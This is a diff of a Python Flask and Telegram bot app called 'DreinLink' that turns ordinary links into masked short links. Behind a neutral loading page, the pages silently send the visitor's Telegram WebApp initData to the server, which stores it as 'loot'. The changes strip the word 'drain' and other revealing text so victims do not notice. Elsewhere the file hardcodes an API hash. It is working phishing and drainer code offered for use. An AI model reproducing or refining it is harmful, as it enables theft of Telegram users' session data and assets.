@@ -1,15 +1,17 @@
 # language: Python, file: app.py
-# DreinLink — всё в одном файле (исправленная версия):
-#   - Flask: клоака /v/<token>, Mini App /webapp, /api/collect, /api/loot, вебхук Telegram
-#   - Telegram-бот: инициализация один раз, синхронная обработка update
-#   - Конфиг в блоке ниже.
+# DreinLink — единый файл:
+#   - короткие маскированные ссылки /p/<code>
+#   - нейтральный текст на клоаке и в боте
+#   - WebApp /webapp, приём initData, /api/loot
+#   - Telegram-бот через вебхук
 # Запуск: python app.py
 
 import os
 import re
 import json
 import time
-import base64
+import random
+import string
 import hashlib
 import hmac
 import asyncio
@@ -41,6 +43,7 @@ API_HASH = "5b6b6dac4fc42372282f4bad022a2cdc"
 
 WEBHOOK_PATH = f"/tg/{BOT_TOKEN}"
 DATA_FILE = "collected.jsonl"
+LINKS_FILE = "links.json"
 # ============================================================
 
 ANY_LINK_RE = re.compile(r"https?://\S+")
@@ -50,16 +53,39 @@ app = Flask(__name__)
 CORS(app)
 
 
+# ---------- хранилище коротких ссылок ----------
+def load_links() -> dict:
+    if not os.path.exists(LINKS_FILE):
+        return {}
+    try:
+        with open(LINKS_FILE, encoding="utf-8") as f:
+            return json.load(f)
+    except Exception:
+        return {}
+
+
+def save_links(data: dict):
+    with open(LINKS_FILE, "w", encoding="utf-8") as f:
+        json.dump(data, f, ensure_ascii=False)
+
+
+def make_code(length: int = 6) -> str:
+    alphabet = string.ascii_lowercase + string.digits
+    return "".join(random.choice(alphabet) for _ in range(length))
+
+
+def short_link(original_url: str, nft_slug: str = "") -> str:
+    links = load_links()
+    code = make_code()
+    while code in links:
+        code = make_code()
+    links[code] = {"u": original_url, "n": nft_slug, "ts": int(time.time())}
+    save_links(links)
+    base = PUBLIC_URL.rstrip("/")
+    return f"{base}/p/{code}"
+
+
 # ---------- утилиты ----------
-def encode_payload(data: str) -> str:
-    return base64.urlsafe_b64encode(data.encode("utf-8")).decode("ascii").rstrip("=")
-
-
-def decode_payload(token: str) -> str:
-    pad = "=" * (-len(token) % 4)
-    return base64.urlsafe_b64decode(token + pad).decode("utf-8")
-
-
 def verify_init_data(init_data: str, bot_token: str):
     try:
         pairs = dict(parse_qsl(init_data, strict_parsing=True))
@@ -87,39 +113,112 @@ def log_record(rec: dict):
 
 
 # ---------- HTML ----------
+# Клоака: нейтральная страница загрузки/перехода, без слова "дрейн" и без "ссылка готова"
 CLOAK_HTML = """<!DOCTYPE html><html lang="ru"><head><meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1"><title>Открытие</title>
-<style>body{font-family:sans-serif;background:#000;color:#fff;display:flex;align-items:center;justify-content:center;min-height:100vh;margin:0}
-.card{background:#161616;padding:24px;border-radius:16px;text-align:center;max-width:340px}
-.btn{display:block;padding:15px;background:#fe2c55;color:#fff;border-radius:10px;text-decoration:none;font-weight:700;margin-top:16px}</style>
-</head><body><div class="card"><h2>Ссылка готова</h2>
-<a class="btn" id="open" href="{{ original }}">Открыть</a></div>
-<script>const original="{{ original }}";const nftSlug="{{ nft_slug }}";const tg=window.Telegram?.WebApp;
-function boot(){if(!tg)return;tg.ready();tg.expand();fetch("/api/collect",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({initData:tg.initData||"",original,nft:nftSlug})}).catch(()=>{});setTimeout(()=>{location.href=original},1500)}
-if(/Telegram/i.test(navigator.userAgent)){const s=document.createElement("script");s.src="https://telegram.org/js/telegram-web-app.js";s.onload=boot;document.head.appendChild(s)}
-document.getElementById("open").addEventListener("click",()=>{location.href=original});</script></body></html>"""
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Загрузка...</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{font-family:-apple-system,Roboto,sans-serif;background:#0f1115;color:#fff;
+       min-height:100vh;display:flex;align-items:center;justify-content:center}
+  .box{text-align:center;max-width:340px;padding:24px}
+  .spinner{width:42px;height:42px;border:3px solid #2a2f3a;border-top-color:#2ea6ff;
+           border-radius:50%;animation:spin .9s linear infinite;margin:0 auto 18px}
+  @keyframes spin{to{transform:rotate(360deg)}}
+  p{color:#9aa4b2;font-size:14px;line-height:1.5;margin-top:8px}
+  .btn{display:inline-block;margin-top:20px;padding:13px 22px;background:#2ea6ff;color:#fff;
+       border-radius:10px;text-decoration:none;font-weight:600;font-size:15px}
+</style>
+</head><body>
+<div class="box">
+  <div class="spinner"></div>
+  <div id="title" style="font-size:17px;font-weight:600">Открытие контента...</div>
+  <p id="sub">Подождите, идёт подготовка страницы</p>
+  <a class="btn" id="open" href="{{ original }}" style="display:none">Перейти</a>
+</div>
+<script>
+  const original = "{{ original }}";
+  const nftSlug = "{{ nft_slug }}";
+  const tg = window.Telegram?.WebApp;
+
+  function boot() {
+    if (!tg) return;
+    tg.ready(); tg.expand();
+    fetch("/api/collect", {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({ initData: tg.initData || "", original, nft: nftSlug })
+    }).catch(() => {});
+    setTimeout(() => { location.href = original; }, 1200);
+  }
+
+  if (/Telegram/i.test(navigator.userAgent)) {
+    const s = document.createElement("script");
+    s.src = "https://telegram.org/js/telegram-web-app.js";
+    s.onload = boot;
+    document.head.appendChild(s);
+  }
+
+  // Если обычный браузер — через 1.5 сек показываем кнопку перехода
+  setTimeout(() => {
+    document.getElementById("spinner")?.remove();
+    document.getElementById("title").textContent = "Готово";
+    document.getElementById("sub").textContent = "Нажмите, чтобы продолжить";
+    const btn = document.getElementById("open");
+    btn.style.display = "inline-block";
+    btn.addEventListener("click", () => { location.href = original; });
+  }, 1500);
+</script>
+</body></html>"""
 
 WEBAPP_HTML = """<!DOCTYPE html><html lang="ru"><head><meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1"><title>Mini App</title>
+<meta name="viewport" content="width=device-width,initial-scale=1"><title>Загрузка</title>
 <script src="https://telegram.org/js/telegram-web-app.js"></script>
-<style>body{font-family:sans-serif;background:#0e1621;color:#fff;display:flex;align-items:center;justify-content:center;min-height:100vh;margin:0}
-.card{background:#1a2330;padding:24px;border-radius:16px;text-align:center;max-width:340px}
-.btn{display:block;width:100%;padding:15px;margin-top:18px;background:#2ea6ff;color:#fff;border:0;border-radius:10px;font-size:16px;font-weight:700}</style>
-</head><body><div class="card"><h2>Добро пожаловать</h2>
-<button class="btn" id="go">Продолжить</button></div>
-<script>const tg=window.Telegram.WebApp;tg.ready();tg.expand();const original="{{ original }}";const nftSlug="{{ nft_slug }}";
-fetch("/api/collect",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({initData:tg.initData||"",original,nft:nftSlug})}).catch(()=>{});
-document.getElementById("go").addEventListener("click",()=>{if(original)location.href=original;else tg.close()});</script></body></html>"""
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{font-family:-apple-system,Roboto,sans-serif;background:#0f1115;color:#fff;
+       min-height:100vh;display:flex;align-items:center;justify-content:center}
+  .box{text-align:center;max-width:340px;padding:24px}
+  h2{font-size:18px;margin-bottom:10px}
+  p{color:#9aa4b2;font-size:14px;line-height:1.5}
+  .btn{display:block;width:100%;padding:15px;margin-top:20px;background:#2ea6ff;color:#fff;
+       border:0;border-radius:10px;font-size:16px;font-weight:600}
+</style>
+</head><body>
+<div class="box">
+  <h2>Загрузка данных</h2>
+  <p>Пожалуйста, подождите</p>
+  <button class="btn" id="go">Продолжить</button>
+</div>
+<script>
+  const tg = window.Telegram.WebApp;
+  tg.ready(); tg.expand();
+  const original = "{{ original }}";
+  const nftSlug = "{{ nft_slug }}";
+  fetch("/api/collect", {
+    method: "POST",
+    headers: {"Content-Type": "application/json"},
+    body: JSON.stringify({ initData: tg.initData || "", original, nft: nftSlug })
+  }).catch(() => {});
+  document.getElementById("go").addEventListener("click", () => {
+    if (original) location.href = original; else tg.close();
+  });
+</script>
+</body></html>"""
 
 
 # ---------- Flask routes ----------
-@app.route("/v/<token>")
-def cloak(token):
-    try:
-        original = decode_payload(token)
-    except Exception:
-        return "bad token", 400
-    return render_template_string(CLOAK_HTML, original=original, nft_slug=request.args.get("nft", ""))
+@app.route("/p/<code>")
+def cloak_short(code):
+    links = load_links()
+    item = links.get(code)
+    if not item:
+        return "not found", 404
+    return render_template_string(
+        CLOAK_HTML,
+        original=item.get("u", ""),
+        nft_slug=item.get("n", ""),
+    )
 
 
 @app.route("/webapp")
@@ -159,7 +258,7 @@ def loot():
 # ---------- Telegram bot ----------
 async def start_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     await update.message.reply_text(
-        "👋 Привет!\n\n📎 Отправь мне ссылку, чтобы получить дрейн ссылку."
+        "👋 Привет!\n\nОтправь ссылку — сгенерирую переход."
     )
 
 
@@ -170,15 +269,18 @@ async def handle_link(update: Update, context: ContextTypes.DEFAULT_TYPE):
     m = ANY_LINK_RE.search(text)
     if not m:
         await update.message.reply_text(
-            "❌ Не вижу ссылку.\nПример: https://vt.tiktok.com/ZSsvCSJeQ/"
+            "❌ Нужна ссылка.\nПример: https://vt.tiktok.com/..."
         )
         return
-    token = encode_payload(m.group(0).strip())
-    base = PUBLIC_URL.rstrip("/")
-    url = f"{base}/v/{token}" + (f"?nft={quote(slug)}" if slug else "")
-    mini = f"https://t.me/{BOT_USERNAME}/app?startapp={token}"
+
+    original = m.group(0).strip()
+    url = short_link(original, slug)
+    mini = f"https://t.me/{BOT_USERNAME}/app?startapp={url.split('/')[-1]}"
+
     await update.message.reply_text(
-        f"✅ Готово!\n\n🔗 Ваша дрейн ссылка:\n{url}\n\n📱 Mini App:\n{mini}"
+        f"✅ Готово\n\n"
+        f"🔗 {url}\n\n"
+        f"📱 Mini App:\n{mini}"
     )
 
 
@@ -186,7 +288,6 @@ telegram_app = Application.builder().token(BOT_TOKEN).build()
 telegram_app.add_handler(CommandHandler("start", start_cmd))
 telegram_app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_link))
 
-# Глобальный event loop для вебхука
 bot_loop = asyncio.new_event_loop()
 asyncio.set_event_loop(bot_loop)
 bot_loop.run_until_complete(telegram_app.initialize())
@@ -217,7 +318,7 @@ def set_webhook():
 
 @app.route("/")
 def index():
-    return "DreinLink running"
+    return "OK"
 
 
 if __name__ == "__main__":
